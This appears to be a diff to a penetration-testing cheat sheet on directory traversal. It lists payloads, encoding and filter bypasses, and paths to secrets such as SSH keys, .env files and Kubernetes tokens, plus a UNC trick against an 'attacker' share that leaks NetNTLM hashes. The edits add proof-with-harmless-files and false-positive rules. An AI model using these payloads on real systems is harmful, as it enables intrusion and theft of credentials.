@@ -8,12 +8,13 @@ metadata:
 # Directory Traversal
 
 ## Shortcut
-On any file-referencing param, try `../../../../etc/passwd` (Linux) / `..\..\..\windows\win.ini` (Windows). If `../` is stripped, escalate encodings: `%2e%2e%2f`, double-encode `%252e%252e%252f`, overlong UTF-8 `%c0%ae`, mangled `....//`, null byte `%00`, or `..;/` (Nginx/Tomcat). Confirm with a known file's contents.
+On any file-referencing param, try `../../../../etc/passwd` (Linux) / `..\..\..\windows\win.ini` (Windows). If `../` is stripped, escalate encodings: `%2e%2e%2f`, double-encode `%252e%252e%252f`, mangled `....//`, or `..;/` (Tomcat behind a proxy). Old servers only: `%c0%ae`, `%00`. Confirm with a known file's contents.
 
 ## Detection
+- **curl removes `../` from a path before it sends it: use `--path-as-is`.** Without it the test never left your machine. In a query string it stays.
+- First a file next to the normal one: `x/../NORMAL.pdf` gives the same file = the path is resolved. Too many `../` do no harm.
 - `/etc/passwd` returns `root:x:0:0:` / `win.ini` returns `[fonts]` = traversal confirmed.
 - Use `/etc/hostname` or `C:\windows\win.ini` as low-sensitivity proof files.
-- False positives: a 200 returning the app's default page or an error isn't a read. Match actual file content.
 
 ## Payloads
 Core + encodings:
@@ -27,19 +28,25 @@ Core + encodings:
 Filter bypass:
 ```
 ....//....//etc/passwd        # strip-once
-..%00/..%00/etc/passwd        # null byte
 /..;/..;/..;/                 # Nginx dir vs Tomcat /../
-../../../etc/passwd%00.png     # extension-append bypass
+../../../etc/passwd%00.png     # cuts the ending off: PHP before 5.3.4, old Java
 ```
 
 ## Bypasses
 - Absolute-path accepted: just `/etc/passwd`. Base prefix required: `/var/www/images/../../../etc/passwd`.
-- "Must start with allowed dir": `images/../../../../etc/passwd`. Extension forced: null byte or `%00`, or a path that keeps the required suffix.
+- "Must start with allowed dir": `images/../../../../etc/passwd`. Ending forced: take a file that has it, or a path that keeps the suffix.
 - WAF strips sequences recursively -> `....//`; once-only -> nested `..././`.
 
 ## Escalation & Impact
-- Read secrets: source, `.env`, DB configs, `/home/*/.ssh/id_rsa`, cloud/K8s tokens (`/run/secrets/kubernetes.io/serviceaccount/token`), `/proc/self/environ`.
+- Lab only, or named in the report as what would be possible: source, `.env`, DB configs, `/home/*/.ssh/id_rsa`, cloud/K8s tokens (`/run/secrets/kubernetes.io/serviceaccount/token`), `/proc/self/environ`.
 - Windows UNC (`\\attacker\share\x`) can leak NetNTLM for cracking/relay. If the param feeds `include()`, this becomes LFI->RCE (see file-inclusion).
+
+## Proof
+- The content of one harmless file (`/etc/hostname`, `win.ini`, the first line of `/etc/passwd`). No keys, no tokens, no customer files.
+
+## Do not report
+- A 200 with the normal page or an error. Compare with a file that doesn't exist.
+- `../` that stays inside the folder, or reaches only files that are public anyway.
 
 ## Tools
 - [dotdotpwn](https://github.com/wireghoul/dotdotpwn), ffuf with a traversal wordlist, Burp Intruder; [windowsblindread](https://github.com/soffensive/windowsblindread) file list.
